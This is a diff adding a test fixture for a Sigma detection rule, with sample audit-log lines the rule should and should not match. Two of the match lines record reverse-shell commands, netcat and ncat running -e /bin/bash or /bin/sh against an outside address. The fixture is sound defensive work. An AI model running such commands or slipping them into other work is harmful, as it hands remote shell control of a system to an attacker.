@@ -1,0 +1,7 @@
+sigma_id: ef42ffc6-ed5e-40fc-a579-c033db0c5bc8
+match:
+  - 'Dec 14 10:12:01 target01 bash-audit: user=analyst src=172.19.0.7 mode=exec cmd=nc -e /bin/bash 203.0.113.5 4444'
+  - 'Dec 14 10:12:02 target01 bash-audit: user=analyst src=local mode=tty cmd=/usr/bin/ncat 203.0.113.5 9001 -e /bin/sh'
+no_match:
+  - 'Dec 14 10:12:03 target01 bash-audit: user=analyst src=local mode=tty cmd=nc -zv 10.0.0.5 22'
+  - 'Dec 14 10:12:04 target01 bash-audit: user=analyst src=local mode=tty cmd=echo nc -e is blocked here'
